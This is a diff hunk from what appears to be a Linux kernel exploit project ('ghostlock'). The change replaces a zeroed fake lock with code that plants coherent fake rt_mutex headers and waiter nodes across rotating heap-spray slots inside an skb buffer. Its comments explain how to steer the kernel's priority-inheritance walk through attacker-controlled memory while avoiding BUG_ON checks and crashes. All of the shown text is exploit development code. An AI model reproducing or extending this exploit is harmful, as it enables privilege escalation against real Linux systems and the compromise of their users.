@@ -438,17 +438,57 @@ namespace ghostlock::support {
         for (size_t chunk = 0; chunk < kernel::SKB_SEND_SIZE; chunk += kernel::ORDER3_SIZE) {
             unsigned char *p = skb_buf() + chunk + chunk_bias;
 
-            /* The fake lock the PI walk dequeues through must be an EMPTY
-             * rt_mutex: wait_lock=0 (trylock ok), waiters.rb_root=NULL and
-             * leftmost=NULL (trivial enqueue, no comparator derefs), owner=NULL
-             * (the walk takes the owner-NULL exit at 696-705 right after the
-             * erase, instead of hopping onto the fake task whose unstamped
-             * thread_info kills task_rq_lock). The exit-path wake targets the
-             * poisoned node's task field = init_task = no-op. */
-            put32(p, kernel::LOCK_OFF + 0x00, 0);
-            put64(p, kernel::LOCK_OFF + 0x08, 0);
-            put64(p, kernel::LOCK_OFF + 0x10, 0);
-            put64(p, kernel::LOCK_OFF + 0x18, 0);
+            /* pass6.5 (DIAGNOSIS10 §3): walk-safe fake rt_mutex plant. The
+             * PI walk dequeues through a fake lock whose header must be a
+             * coherent rt_mutex: wait_lock=0 (qspinlock unlocked), a
+             * single-node waiters tree whose root/leftmost = the planted node,
+             * owner=NULL (the walk takes the verified [9] clean exit right
+             * after the requeue, instead of hopping onto a task whose
+             * unstamped thread_info kills task_rq_lock). The legacy page-base
+             * lock (fake_lock: multicast/TCP/legacy consumers) points at the
+             * W0 waiter below (its +0x38 already equals fake_lock, satisfying
+             * rt_mutex_top_waiter's BUG_ON(w->lock == lock)). Each pass6.1
+             * lock slot gets its OWN header + node - the slot rotates per
+             * attempt and BUG_ON forbids a shared node. */
+            {
+                const memory::RtMutexHeaderSpec legacy_header{
+                        static_cast<uintptr_t>(session::g_exploit_session
+                                                        .heap.current.fake_w0),
+                        0};
+                (void) memory::build_rt_mutex_header(
+                        {reinterpret_cast<std::byte *>(p + kernel::LOCK_OFF),
+                         memory::kRtMutexHeaderBytes},
+                        legacy_header);
+            }
+            for (uint32_t slot = 0; slot < attack::kSprayLockSlotRotation;
+                 slot++) {
+                const uintptr_t slot_va = attack::spray_lock_slot(base, slot);
+                const uintptr_t node_va = attack::rt_mutex_node_va(base, slot);
+                const uintptr_t slot_off = slot_va - base;
+                const uintptr_t node_off = node_va - base;
+                /* buffer offset that lands at kernel chunk offset K is
+                 * K - payload_delta (the LOCK_OFF stamp at buffer 0xe80 maps
+                 * to kernel 0x000 in the select layout and 0xe80 in TCP). */
+                const auto plant_at = [p, payload_delta](uintptr_t off) {
+                    return p + static_cast<size_t>(
+                                   static_cast<long long>(off) - payload_delta);
+                };
+                unsigned char *slot_p = plant_at(slot_off);
+                unsigned char *node_p = plant_at(node_off);
+                const memory::RtMutexHeaderSpec header{node_va, 0};
+                const memory::RtMutexWaiterSpec node{
+                        node_va, slot_va,
+                        static_cast<uintptr_t>(waiter_task),
+                        static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO)};
+                (void) memory::build_rt_mutex_header(
+                        {reinterpret_cast<std::byte *>(slot_p),
+                         memory::kRtMutexHeaderBytes},
+                        header);
+                (void) memory::build_rt_mutex_waiter_node(
+                        {reinterpret_cast<std::byte *>(node_p),
+                         memory::kRtMutexWaiterNodeBytes},
+                        node);
+            }
 
             if (compact) {
                 /* Words ride the erase relink: pc = value, rb_left = dest,
